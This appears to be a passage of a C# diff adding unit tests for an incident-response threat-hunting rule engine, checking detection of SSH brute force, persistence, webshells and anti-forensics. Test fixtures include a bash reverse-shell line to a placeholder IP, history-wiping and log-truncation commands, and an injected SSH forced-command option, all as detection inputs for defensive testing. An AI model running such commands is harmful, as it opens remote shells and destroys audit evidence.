+            winFacts.Add(CreateFact("w_proc1", t0, "Process", "Executed", "Path", @"C:\Users\bob\AppData\Local\Temp\evil.exe", "User", @"CONTOSO\bob"));
+            winFacts.Add(CreateFact("w_proc2", t0, "Process", "Executed", "Path", @"C:\Windows\System32\cmd.exe", "User", @"CONTOSO\bob"));
+            winFacts.Add(CreateFact("w_rdp", t0, "LogonSession", "RemoteInteractiveSessionObserved", "User", @"CONTOSO\bob", "LogonType", "10"));
+            winFacts.Add(CreateFact("w_smb", t0, "ServerConnection", "ShareConnectionObserved", "User", @"CONTOSO\bob", "ShareName", "C$", "RemoteName", "FILE-SRV01"));
+            winFacts.Add(CreateFact("w_run", t0, "Autorun", "Persist", "Path", @"C:\Users\bob\AppData\Roaming\upd.exe"));
+            winFacts.Add(CreateFact("w_clear", t0, "EventLog:Security", "LogCleared", "EventId", "1102", "User", @"CONTOSO\bob"));
+            for (int i = 0; i < 60; i++)
+                winFacts.Add(CreateFact("w_fail_" + i, t0.AddSeconds(i), "EventLog:Security", "LogonFailed", "EventId", "4625", "RemoteIP", "10.0.0.99"));
+
+            GuidedHuntResult res = GuidedHuntPack.Evaluate(CreateSyntheticCase("WinOnlyHost", winFacts.ToArray()), true);
+            HashSet<string> ids = RuleIdSet(res);
+            bool hasWindowsHit = ids.Contains("GH-EXEC-SUSPATH-001") && ids.Contains("GH-LOGCLEAR-001");
+            bool anyUnixHit = ids.Any(id => id.StartsWith("GH-UNIX-", StringComparison.OrdinalIgnoreCase));
+            return hasWindowsHit && !anyUnixHit;
+        }
+
+        private static bool GuidedHunt_unix_sshbrute_001_requires_strictly_earlier_timed_failures()
+        {
+            DateTime t0 = new DateTime(2026, 7, 1, 10, 0, 0, DateTimeKind.Utc);
+
+            // 1. 10 untimed failures + 1 verified acceptance -> NO SSHBRUTE-001 match.
+            var untimedCase = new List<Fact>();
+            for (int i = 0; i < 10; i++)
+            {
+                Fact f = CreateFact("ut_f_" + i, DateTime.MinValue, "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "203.0.113.101");
+                f.Details = "origin=verified | source=sshd";
+                untimedCase.Add(f);
+            }
+            Fact utOk = CreateFact("ut_ok", t0, "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root", "RemoteIP", "203.0.113.101");
+            utOk.Details = "origin=verified | source=sshd";
+            untimedCase.Add(utOk);
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("SshUntimed", untimedCase.ToArray()), true))
+                .Contains("GH-UNIX-SSHBRUTE-001"))
+                return false;
+
+            // 2. 1 earlier failure + 9 failures at the acceptance's exact timestamp -> NO SSHBRUTE-001 match.
+            var equalCase = new List<Fact>();
+            Fact oneEarly = CreateFact("eq_early", t0.AddSeconds(-1), "UacAuth", "SshLoginFailed",
+                "TargetUser", "root", "RemoteIP", "203.0.113.102");
+            oneEarly.Details = "origin=verified | source=sshd";
+            equalCase.Add(oneEarly);
+            for (int i = 0; i < 9; i++)
+            {
+                Fact f = CreateFact("eq_same_" + i, t0, "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "203.0.113.102");
+                f.Details = "origin=verified | source=sshd";
+                equalCase.Add(f);
+            }
+            Fact eqOk = CreateFact("eq_ok", t0, "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root", "RemoteIP", "203.0.113.102");
+            eqOk.Details = "origin=verified | source=sshd";
+            equalCase.Add(eqOk);
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("SshEqualTs", equalCase.ToArray()), true))
+                .Contains("GH-UNIX-SSHBRUTE-001"))
+                return false;
+
+            // 3. Untimed failures still count toward SSHBRUTE-002 volume threshold (50+).
+            var volUntimed = new List<Fact>();
+            for (int i = 0; i < 50; i++)
+            {
+                Fact f = CreateFact("vol_ut_" + i, DateTime.MinValue, "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "203.0.113.103");
+                f.Details = "source=sshd";
+                volUntimed.Add(f);
+            }
+            if (!RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("SshVolUntimed", volUntimed.ToArray()), true))
+                .Contains("GH-UNIX-SSHBRUTE-002"))
+                return false;
+
+            // 4. Positive control: 10 strictly earlier failures + 1 verified acceptance -> High match.
+            var strictPos = new List<Fact>();
+            for (int i = 0; i < 10; i++)
+            {
+                Fact f = CreateFact("sp_f_" + i, t0.AddSeconds(-10 + i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "203.0.113.104");
+                f.Details = "origin=verified | source=sshd";
+                strictPos.Add(f);
+            }
+            Fact spOk = CreateFact("sp_ok", t0, "UacAuth", "SshLoginAccepted",
+                "TargetUser", "root", "RemoteIP", "203.0.113.104");
+            spOk.Details = "origin=verified | source=sshd";
+            strictPos.Add(spOk);
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("SshStrictPos", strictPos.ToArray()), true);
+            GuidedHuntRuleMatch mPos = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SSHBRUTE-001", StringComparison.Ordinal));
+            return mPos != null && string.Equals(mPos.Severity, "High", StringComparison.Ordinal);
+        }
+
+        private static bool GuidedHunt_unix_sshbrute_001_scales_linearly_with_25k_failures_and_acceptances()
+        {
+            DateTime t0 = new DateTime(2026, 7, 1, 0, 0, 0, DateTimeKind.Utc);
+            var facts = new List<Fact>(50000);
+            for (int i = 0; i < 25000; i++)
+            {
+                Fact f = CreateFact("sf_" + i.ToString("D5", CultureInfo.InvariantCulture),
+                    t0.AddMilliseconds(i * 10), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "root", "RemoteIP", "198.51.100.200");
+                f.Details = "origin=verified | source=sshd";
+                facts.Add(f);
+            }
+            for (int i = 0; i < 25000; i++)
+            {
+                Fact a = CreateFact("sa_" + i.ToString("D5", CultureInfo.InvariantCulture),
+                    t0.AddHours(1).AddMilliseconds(i * 10), "UacAuth", "SshLoginAccepted",
+                    "TargetUser", "root", "RemoteIP", "198.51.100.200");
+                a.Details = "origin=verified | source=sshd";
+                facts.Add(a);
+            }
+
+            CaseData c = CreateSyntheticCase("SshScale25k", facts.ToArray());
+            Stopwatch sw = Stopwatch.StartNew();
+            GuidedHuntResult res = GuidedHuntPack.Evaluate(c, true);
+            sw.Stop();
+
+            if (sw.ElapsedMilliseconds >= 5000) return false;
+            GuidedHuntRuleMatch m = res.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SSHBRUTE-001", StringComparison.Ordinal));
+            if (m == null || !string.Equals(m.Severity, "High", StringComparison.Ordinal)) return false;
+            if (m.FactIds == null || m.FactIds.Count != 5) return false;
+            if (!string.Equals(m.FactIds[0], "sa_24999", StringComparison.Ordinal)) return false;
+            return (m.Summary ?? "").IndexOf("25000 failures", StringComparison.Ordinal) >= 0;
+        }
+
+        private static bool GuidedHunt_unix_sshkey_001_escaped_options_prevent_comment_injection()
+        {
+            string dirPlain = Path.Combine(Path.GetTempPath(), "ircol_sshkey_plain_" + Guid.NewGuid().ToString("N"));
+            string dirForced = Path.Combine(Path.GetTempPath(), "ircol_sshkey_forced_" + Guid.NewGuid().ToString("N"));
+            try
+            {
+                string keyBlob = Convert.ToBase64String(Encoding.ASCII.GetBytes("synthetic-ed25519-key-material"));
+
+                // 1. Plain key with comment attempting to inject "; options=command=\"/tmp/x\"" -> NO match.
+                string sshDir1 = Path.Combine(dirPlain, "[root]", "home", "alice", ".ssh");
+                Directory.CreateDirectory(sshDir1);
+                File.WriteAllText(Path.Combine(dirPlain, "uac.log"),
+                    "2026-07-01 00:00:00 +0000 INF Unix-like Artifacts Collector\r\n" +
+                    "2026-07-01 00:00:00 +0000 INF Operating system: linux\r\n" +
+                    "2026-07-01 00:00:00 +0000 INF Hostname: SSHKEY-PLAIN\r\n",
+                    new UTF8Encoding(false));
+                File.WriteAllText(Path.Combine(sshDir1, "authorized_keys"),
+                    "ssh-ed25519 " + keyBlob + " note; options=command=\"/tmp/x\"\r\n",
+                    new UTF8Encoding(false));
+
+                CaseData cPlain = CaseManager.LoadCaseFromFolder(dirPlain);
+                cPlain.FactStore = FactStore.BuildFromCase(cPlain);
+                Fact plainFact = cPlain.FactStore.Facts.FirstOrDefault(f =>
+                    string.Equals(f.Source, UacPersistenceNormalizer.SourceName, StringComparison.Ordinal) &&
+                    HasEntity(f, "PersistenceMechanism", "ssh-authorized-key"));
+                if (plainFact == null) return false;
+                if ((plainFact.Details ?? "").IndexOf("note%3B options%3Dcommand%3D", StringComparison.Ordinal) < 0)
+                    return false;
+                if (RuleIdSet(GuidedHuntPack.Evaluate(cPlain, true)).Contains("GH-UNIX-SSHKEY-001"))
+                    return false;
+
+                // 2. Real forced-command key with comment containing "; options=no-pty" -> MUST match, options= before comment=.
+                string sshDir2 = Path.Combine(dirForced, "[root]", "home", "alice", ".ssh");
+                Directory.CreateDirectory(sshDir2);
+                File.WriteAllText(Path.Combine(dirForced, "uac.log"),
+                    "2026-07-01 00:00:00 +0000 INF Unix-like Artifacts Collector\r\n" +
+                    "2026-07-01 00:00:00 +0000 INF Operating system: linux\r\n" +
+                    "2026-07-01 00:00:00 +0000 INF Hostname: SSHKEY-FORCED\r\n",
+                    new UTF8Encoding(false));
+                File.WriteAllText(Path.Combine(sshDir2, "authorized_keys"),
+                    "command=\"/tmp/x\",no-pty ssh-ed25519 " + keyBlob + " note; options=no-pty\r\n",
+                    new UTF8Encoding(false));
+
+                CaseData cForced = CaseManager.LoadCaseFromFolder(dirForced);
+                cForced.FactStore = FactStore.BuildFromCase(cForced);
+                Fact forcedFact = cForced.FactStore.Facts.FirstOrDefault(f =>
+                    string.Equals(f.Source, UacPersistenceNormalizer.SourceName, StringComparison.Ordinal) &&
+                    HasEntity(f, "PersistenceMechanism", "ssh-authorized-key"));
+                if (forcedFact == null) return false;
+                string forcedDetails = forcedFact.Details ?? "";
+                int optIdx = forcedDetails.IndexOf("options=", StringComparison.Ordinal);
+                int cmtIdx = forcedDetails.IndexOf("comment=", StringComparison.Ordinal);
+                if (optIdx < 0 || cmtIdx < 0 || optIdx > cmtIdx) return false;
+                if (!RuleIdSet(GuidedHuntPack.Evaluate(cForced, true)).Contains("GH-UNIX-SSHKEY-001"))
+                    return false;
+
+                // 3. Consumer takes first options= field and decodes %25 only once.
+                DateTime t0 = new DateTime(2026, 7, 1, 12, 0, 0, DateTimeKind.Utc);
+                Fact dupOpt = CreateFact("k_dup", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                    "PersistenceMechanism", "ssh-authorized-key", "User", "alice");
+                dupOpt.Details = "mechanism=ssh-authorized-key; options=no-pty; options=command%3D\"/tmp/x\"";
+                if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("SshKeyDupOpt", dupOpt), true))
+                    .Contains("GH-UNIX-SSHKEY-001"))
+                    return false;
+
+                Fact dblEncoded = CreateFact("k_dbl", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                    "PersistenceMechanism", "ssh-authorized-key", "User", "alice");
+                dblEncoded.Details = "mechanism=ssh-authorized-key; options=command%253D\"/tmp/x\"";
+                return !RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("SshKeyDblEnc", dblEncoded), true))
+                    .Contains("GH-UNIX-SSHKEY-001");
+            }
+            finally
+            {
+                TryDeleteDir(dirPlain);
+                TryDeleteDir(dirForced);
+            }
+        }
+
+        private static bool GuidedHunt_unix_auth_trust_parsing_edge_cases_and_webshell_remote_wording()
+        {
+            DateTime t0 = new DateTime(2026, 7, 2, 10, 0, 0, DateTimeKind.Utc);
+
+            // 1. Unflagged text success with escaped origin%3Dverified in a value -> Medium, NEVER High.
+            var textInjected = new List<Fact>();
+            for (int i = 0; i < 10; i++)
+            {
+                Fact f = CreateFact("ti_f_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed",
+                    "TargetUser", "alice", "RemoteIP", "198.51.100.210");
+                f.Details = "port=22 | source=sshd";
+                textInjected.Add(f);
+            }
+            Fact tiOk = CreateFact("ti_ok", t0.AddSeconds(30), "UacAuth", "SshLoginAccepted",
+                "TargetUser", "alice", "RemoteIP", "198.51.100.210");
+            tiOk.Details = "note=x%20%7C%20origin%3Dverified | port=22 | source=sshd";
+            textInjected.Add(tiOk);
+            GuidedHuntResult rTi = GuidedHuntPack.Evaluate(CreateSyntheticCase("AuthTextInj", textInjected.ToArray()), true);
+            GuidedHuntRuleMatch mTi = rTi.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-SSHBRUTE-001", StringComparison.Ordinal));
+            if (mTi == null || !string.Equals(mTi.Severity, "Medium", StringComparison.Ordinal)) return false;
+
+            // 2. Duplicate origin fields -> unverified (neither trusted nor text-sourced).
+            GuidedHuntPack.UacAuthTrustInfo dupOrigin = GuidedHuntPack.ParseUacAuthDetails("origin=verified | origin=verified | source=sshd");
+            if (dupOrigin.IsTrusted || dupOrigin.IsTextSourced || !string.Equals(dupOrigin.Origin, "unverified", StringComparison.Ordinal))
+                return false;
+
+            // 3. Unknown or empty origin value -> neither trusted nor text-sourced.
+            GuidedHuntPack.UacAuthTrustInfo unknownOrigin = GuidedHuntPack.ParseUacAuthDetails("origin=custom-plugin | source=sshd");
+            if (!unknownOrigin.HasOrigin || unknownOrigin.IsTrusted || unknownOrigin.IsTextSourced)
+                return false;
+            GuidedHuntPack.UacAuthTrustInfo emptyOrigin = GuidedHuntPack.ParseUacAuthDetails("origin= | source=sshd");
+            if (!emptyOrigin.HasOrigin || emptyOrigin.IsTrusted || emptyOrigin.IsTextSourced)
+                return false;
+
+            // 4. %25 decoded only once (origin=%2576erified stays "%76erified", NOT "verified").
+            GuidedHuntPack.UacAuthTrustInfo singleDecode = GuidedHuntPack.ParseUacAuthDetails("origin=%2576erified | source=sshd");
+            if (singleDecode.IsTrusted || !string.Equals(singleDecode.Origin, "%76erified", StringComparison.Ordinal))
+                return false;
+
+            // 5. Each flag on its own (user_suspicious alone, remote_ambiguous alone) invalidates both trusted and text-sourced.
+            GuidedHuntPack.UacAuthTrustInfo onlyUserSusp = GuidedHuntPack.ParseUacAuthDetails("origin=verified | user_suspicious=1");
+            if (!onlyUserSusp.UserSuspicious || onlyUserSusp.RemoteAmbiguous || onlyUserSusp.IsTrusted || onlyUserSusp.IsTextSourced)
+                return false;
+            GuidedHuntPack.UacAuthTrustInfo onlyRemoteAmbig = GuidedHuntPack.ParseUacAuthDetails("origin=verified | remote_ambiguous=1");
+            if (onlyRemoteAmbig.UserSuspicious || !onlyRemoteAmbig.RemoteAmbiguous || onlyRemoteAmbig.IsTrusted || onlyRemoteAmbig.IsTextSourced)
+                return false;
+            GuidedHuntPack.UacAuthTrustInfo textRemoteAmbig = GuidedHuntPack.ParseUacAuthDetails("remote_ambiguous=1 | source=sshd");
+            if (textRemoteAmbig.IsTrusted || textRemoteAmbig.IsTextSourced)
+                return false;
+
+            // 6. Untimed acceptance after 10 timed failures -> NO match; equal timestamps -> NO match.
+            var untimedAcc = new List<Fact>();
+            for (int i = 0; i < 10; i++)
+                untimedAcc.Add(CreateFact("ua_f_" + i, t0.AddSeconds(i), "UacAuth", "SshLoginFailed", "RemoteIP", "198.51.100.211"));
+            Fact uaOk = CreateFact("ua_ok", DateTime.MinValue, "UacAuth", "SshLoginAccepted", "RemoteIP", "198.51.100.211");
+            uaOk.Details = "origin=verified";
+            untimedAcc.Add(uaOk);
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("AuthUntimedAcc", untimedAcc.ToArray()), true))
+                .Contains("GH-UNIX-SSHBRUTE-001"))
+                return false;
+
+            // 7. WEBSHELL summary uses "distinct remote(s):" rather than "remote IP(s)" when RemoteName is present.
+            Fact webName = CreateFact("web_name", t0, "UacWebServer", "HttpRequestObserved",
+                "RemoteName", "proxy.internal.local", "HttpMethod", "GET", "RequestTarget", "/uploads/shell.php", "HttpStatus", "200");
+            GuidedHuntResult rWeb = GuidedHuntPack.Evaluate(CreateSyntheticCase("WebRemoteName", webName), true);
+            GuidedHuntRuleMatch mWeb = rWeb.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-WEBSHELL-001", StringComparison.Ordinal));
+            if (mWeb == null) return false;
+            string webSummary = mWeb.Summary ?? "";
+            if (webSummary.IndexOf("distinct remote(s):", StringComparison.Ordinal) < 0) return false;
+            if (webSummary.IndexOf("remote IP(s)", StringComparison.OrdinalIgnoreCase) >= 0) return false;
+            return webSummary.IndexOf("proxy.internal.local", StringComparison.Ordinal) >= 0;
+        }
+
+        private static bool GuidedHunt_unix_persist_001_cron_periodic_run_parts_filter()
+        {
+            DateTime t0 = new DateTime(2026, 7, 3, 10, 0, 0, DateTimeKind.Utc);
+
+            // 1. Debian .placeholder under /etc/cron.{hourly,daily,weekly,monthly} -> NO match.
+            Fact placeholder = CreateFact("cp_ph", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "cron-periodic-script", "PersistenceName", ".placeholder",
+                "Path", "/etc/cron.daily/.placeholder", "Path", "root/etc/cron.daily/.placeholder",
+                "CommandLine", "/etc/cron.daily/.placeholder");
+            placeholder.Details = "platform=Unix; mechanism=cron-periodic-script; name=.placeholder; source=root/etc/cron.daily/.placeholder";
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("CronPlaceholder", placeholder), true))
+                .Contains("GH-UNIX-PERSIST-001"))
+                return false;
+
+            // 2. /etc/cron.daily/.x even with a reverse-shell body -> NO match (run-parts skips dotfiles).
+            Fact dotScript = CreateFact("cp_dotx", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "cron-periodic-script", "PersistenceName", ".x",
+                "Path", "/etc/cron.daily/.x", "Path", "root/etc/cron.daily/.x",
+                "CommandLine", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1");
+            dotScript.Details = "platform=Unix; mechanism=cron-periodic-script; name=.x; source=root/etc/cron.daily/.x";
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("CronDotX", dotScript), true))
+                .Contains("GH-UNIX-PERSIST-001"))
+                return false;
+
+            // 3. Name containing '.' (backup.sh): Debian run-parts skips it but RHEL run-parts runs it,
+            //    so round 4 still raises the lead (flagged run_parts_debian_skips by the deriver).
+            Fact dottedExt = CreateFact("cp_ext", t0, "UacPersistence", "PersistenceConfigurationObserved",
+                "PersistenceMechanism", "cron-periodic-script", "PersistenceName", "backup.sh",
+                "Path", "/etc/cron.daily/backup.sh", "Path", "root/etc/cron.daily/backup.sh",
+                "CommandLine", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1");
+            dottedExt.Details = "platform=Unix; mechanism=cron-periodic-script; name=backup.sh; source=root/etc/cron.daily/backup.sh";
+            if (!RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("CronDotExt", dottedExt), true))
+                .Contains("GH-UNIX-PERSIST-001"))
+                return false;
+
+            return UnixR3_periodic_cron_real_intake();
+        }
+
+        private static bool GuidedHunt_unix_antifor_001_history_tamper_requires_modifying_action()
+        {
+            DateTime t0 = new DateTime(2026, 7, 4, 10, 0, 0, DateTimeKind.Utc);
+
+            // 1. Negatives: linpeas-style find mentioning .bash_history (and rm) must NOT match.
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("find / -name .bash_history -o -name x") != null) return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("find / -name .bash_history -o -name rm -o -name x 2>/dev/null") != null) return false;
+            var linpeas = new StringBuilder("find / -type f");
+            for (int i = 0; i < 120; i++)
+                linpeas.Append(" -o -name item").Append(i.ToString(CultureInfo.InvariantCulture));
+            linpeas.Append(" -o -name .bash_history -o -name rm 2>/dev/null");
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand(linpeas.ToString()) != null) return false;
+            if (GuidedHuntPack.MatchSuspiciousUnixCommand("export HISTCONTROL=ignorespace") != null) return false;
+
+            Fact findFact = CreateFact("af_find", t0, "UacAudit", "ProcessExecutionObserved",
+                "User", "alice", "CommandLine", "find / -name .bash_history -o -name x 2>/dev/null");
+            Fact hcOnly = CreateFact("af_hc_only", t0.AddSeconds(1), "UacShellHistory", "ShellCommandRecorded",
+                "User", "alice", "CommandLine", "export HISTCONTROL=ignorespace");
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("AntiForNegFind", findFact, hcOnly), true))
+                .Contains("GH-UNIX-ANTIFOR-001"))
+                return false;
+
+            // 2. Positives: explicit modifying history-tamper commands.
+            string[] positives = new string[]
+            {
+                "rm -f ~/.bash_history",
+                "shred -u /root/.bash_history",
+                "truncate -s 0 ~/.zsh_history",
+                "unlink ~/.bash_history",
+                "srm ~/.bash_history",
+                "> ~/.bash_history",
+                "cat /dev/null > ~/.bash_history",
+                "echo '' >> ~/.zsh_history",
+                "ln -sf /dev/null ~/.bash_history",
+                "ln -s /dev/null /root/.bash_history",
+                "unset HISTFILE",
+                "HISTFILE=/dev/null",
+                "export HISTSIZE=0",
+                "HISTFILESIZE=0",
+                "history -c",
+                "history -w /dev/null",
+                "set +o history"
+            };
+            for (int i = 0; i < positives.Length; i++)
+            {
+                if (!string.Equals(GuidedHuntPack.MatchSuspiciousUnixCommand(positives[i]), "history-tamper", StringComparison.Ordinal))
+                    return false;
+            }
+
+            // 3. Rule-level verification for required positives and HISTCONTROL pairing.
+            Fact rmFact = CreateFact("af_rm", t0, "UacShellHistory", "ShellCommandRecorded", "CommandLine", "rm -f ~/.bash_history");
+            Fact lnFact = CreateFact("af_ln", t0.AddSeconds(1), "UacShellHistory", "ShellCommandRecorded", "CommandLine", "ln -sf /dev/null ~/.bash_history");
+            Fact unsetFact = CreateFact("af_unset", t0.AddSeconds(2), "UacShellHistory", "ShellCommandRecorded", "CommandLine", "unset HISTFILE");
+            GuidedHuntResult rPos = GuidedHuntPack.Evaluate(CreateSyntheticCase("AntiForPosMod", rmFact, lnFact, unsetFact), true);
+            GuidedHuntRuleMatch mPos = rPos.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ANTIFOR-001", StringComparison.Ordinal));
+            if (mPos == null || !string.Equals(mPos.Severity, "High", StringComparison.Ordinal)) return false;
+
+            Fact hcPaired1 = CreateFact("af_hcp1", t0, "UacShellHistory", "ShellCommandRecorded", "CommandLine", "export HISTCONTROL=ignorespace");
+            Fact hcPaired2 = CreateFact("af_hcp2", t0.AddSeconds(1), "UacAudit", "ProcessExecutionObserved", "CommandLine", "journalctl --vacuum-time=1s");
+            GuidedHuntResult rPair = GuidedHuntPack.Evaluate(CreateSyntheticCase("AntiForHcPair", hcPaired1, hcPaired2), true);
+            GuidedHuntRuleMatch mPair = rPair.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ANTIFOR-001", StringComparison.Ordinal));
+            return mPair != null && string.Equals(mPair.Severity, "High", StringComparison.Ordinal);
+        }
+
+        private static bool GuidedHunt_unix_antifor_001_journalctl_low_alone_high_when_paired()
+        {
+            DateTime t0 = new DateTime(2026, 7, 5, 10, 0, 0, DateTimeKind.Utc);
+
+            Fact rotate = CreateFact("j_rot", t0, "UacAudit", "ProcessExecutionObserved",
+                "User", "root", "CommandLine", "journalctl --rotate");
+            GuidedHuntResult rRot = GuidedHuntPack.Evaluate(CreateSyntheticCase("JournalRotLow", rotate), true);
+            GuidedHuntRuleMatch mRot = rRot.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ANTIFOR-001", StringComparison.Ordinal));
+            if (mRot == null || !string.Equals(mRot.Severity, "Low", StringComparison.Ordinal)) return false;
+
+            Fact vacuum = CreateFact("j_vac", t0, "UacAudit", "ProcessExecutionObserved",
+                "User", "root", "CommandLine", "journalctl --vacuum-time=7d");
+            GuidedHuntResult rVac = GuidedHuntPack.Evaluate(CreateSyntheticCase("JournalVacLow", vacuum), true);
+            GuidedHuntRuleMatch mVac = rVac.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ANTIFOR-001", StringComparison.Ordinal));
+            if (mVac == null || !string.Equals(mVac.Severity, "Low", StringComparison.Ordinal)) return false;
+
+            // Paired with history-tamper or /var/log/ destruction -> High.
+            Fact trunc = CreateFact("j_trunc", t0.AddSeconds(2), "UacAudit", "ProcessExecutionObserved",
+                "User", "root", "CommandLine", "truncate -s 0 /var/log/auth.log");
+            GuidedHuntResult rHigh = GuidedHuntPack.Evaluate(CreateSyntheticCase("JournalPairedHigh", vacuum, trunc), true);
+            GuidedHuntRuleMatch mHigh = rHigh.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ANTIFOR-001", StringComparison.Ordinal));
+            return mHigh != null && string.Equals(mHigh.Severity, "High", StringComparison.Ordinal);
+        }
+
+        private static bool GuidedHunt_unix_staging_path_excludes_xdg_local_prefixes()
+        {
+            // XDG standard prefixes must NOT be treated as hidden staging paths.
+            if (GuidedHuntPack.IsUnixStagingPath("~/.local/bin/mytool")) return false;
+            if (GuidedHuntPack.IsUnixStagingPath("/home/alice/.local/bin/pipx")) return false;
+            if (GuidedHuntPack.IsUnixStagingPath("/root/.local/bin/helper")) return false;
+            if (GuidedHuntPack.IsUnixStagingPath("~/.local/share/flatpak/exports/bin/app")) return false;
+            if (GuidedHuntPack.IsUnixStagingPath("/home/alice/.local/share/flatpak/app/org.example/run")) return false;
+            if (GuidedHuntPack.IsUnixStagingDirectory("/home/alice/.local/bin")) return false;
+            if (GuidedHuntPack.IsUnixStagingDirectory("/home/alice/.local/share/flatpak")) return false;
+
+            // /tmp, /var/tmp, /dev/shm, non-XDG .local paths, and deeper dot-segments MUST remain staging.
+            if (!GuidedHuntPack.IsUnixStagingPath("/tmp/dropper")) return false;
+            if (!GuidedHuntPack.IsUnixStagingPath("/var/tmp/stage")) return false;
+            if (!GuidedHuntPack.IsUnixStagingPath("/dev/shm/kit/top")) return false;
+            if (!GuidedHuntPack.IsUnixStagingPath("/home/alice/.cache/implant")) return false;
+            if (!GuidedHuntPack.IsUnixStagingPath("/home/alice/.local/evil")) return false;
+            if (!GuidedHuntPack.IsUnixStagingPath("/home/alice/.local/bin/.hidden")) return false;
+            if (!GuidedHuntPack.IsUnixStagingPath("/tmp/.local/bin/evil")) return false;
+            if (!GuidedHuntPack.IsUnixStagingDirectory("/tmp")) return false;
+            if (!GuidedHuntPack.IsUnixStagingDirectory("/dev/shm")) return false;
+            return GuidedHuntPack.IsUnixStagingDirectory("/home/alice/.hidden");
+        }
+
+        private static bool AnalyzeFolder_uac_process_links_and_hidden_pids_parse_and_caps()
+        {
+            // 1. Direct parser unit checks: exact sample line, padded columns, target containing " -> ", missing/garbage lines.
+            string pid;
+            string target;
+            bool deleted;
+
+            string sampleExe = "lrwxrwxrwx 1 root                         7823 0 Mar 24 19:38 /proc/977/exe -> /dev/shm/kit/top (deleted)";
+            if (!UacProcessLinkDeriver.TryParseProcLinkLine(sampleExe, "exe", out pid, out target, out deleted))
+                return false;
+            if (pid != "977" || target != "/dev/shm/kit/top" || !deleted) return false;
+
+            string paddedCwd = "lrwxrwxrwx   1   root                         7823   0 Mar 24 19:38 /proc/977/cwd -> /dev/shm/kit";
+            if (!UacProcessLinkDeriver.TryParseProcLinkLine(paddedCwd, "cwd", out pid, out target, out deleted))
+                return false;
+            if (pid != "977" || target != "/dev/shm/kit" || deleted) return false;
+
+            string arrowTarget = "lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/555/exe -> /tmp/a -> b (deleted)";
+            if (!UacProcessLinkDeriver.TryParseProcLinkLine(arrowTarget, "exe", out pid, out target, out deleted))
+                return false;
+            if (pid != "555" || target != "/tmp/a -> b" || !deleted) return false;
+
+            // Missing arrow, garbage, and mismatched link type must return false.
+            if (UacProcessLinkDeriver.TryParseProcLinkLine("lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/977/exe", "exe", out pid, out target, out deleted))
+                return false;
+            if (UacProcessLinkDeriver.TryParseProcLinkLine("ls: cannot read symbolic link '/proc/1/exe': Permission denied", "exe", out pid, out target, out deleted))
+                return false;
+            if (UacProcessLinkDeriver.TryParseProcLinkLine(paddedCwd, "exe", out pid, out target, out deleted))
+                return false;
+            if (!UacProcessLinkDeriver.TryParseHiddenPidLine("  977  ", out pid) || pid != "977")
+                return false;
+            if (UacProcessLinkDeriver.TryParseHiddenPidLine("not-a-pid", out pid))
+                return false;
+            if (UacProcessLinkDeriver.TryParseHiddenPidLine("0", out pid))
+                return false;
+
+            // 2. End-to-end UAC folder intake + escaping + rule firing + line-length and 50,000-line caps.
+            string dir = Path.Combine(Path.GetTempPath(), "ircol_uac_proclinks_" + Guid.NewGuid().ToString("N"));
+            string capDir = Path.Combine(Path.GetTempPath(), "ircol_uac_proccaps_" + Guid.NewGuid().ToString("N"));
+            try
+            {
+                string procDir = Path.Combine(dir, "live_response", "process");
+                Directory.CreateDirectory(procDir);
+                File.WriteAllText(Path.Combine(dir, "uac.log"),
+                    "2026-03-24 19:38:00 +0000 INF Unix-like Artifacts Collector\r\n" +
+                    "2026-03-24 19:38:00 +0000 INF Operating system: linux\r\n" +
+                    "2026-03-24 19:38:00 +0000 INF Hostname: ROOTKIT-HOST\r\n",
+                    new UTF8Encoding(false));
+
+                File.WriteAllText(Path.Combine(procDir, "running_processes_full_paths.txt"),
+                    sampleExe + "\r\n" +
+                    "lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/939/exe -> /dev/shm/kit/agent\r\n" +
+                    "lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/800/exe -> /tmp/weird;deleted=false\x1b[31m\r\n" +
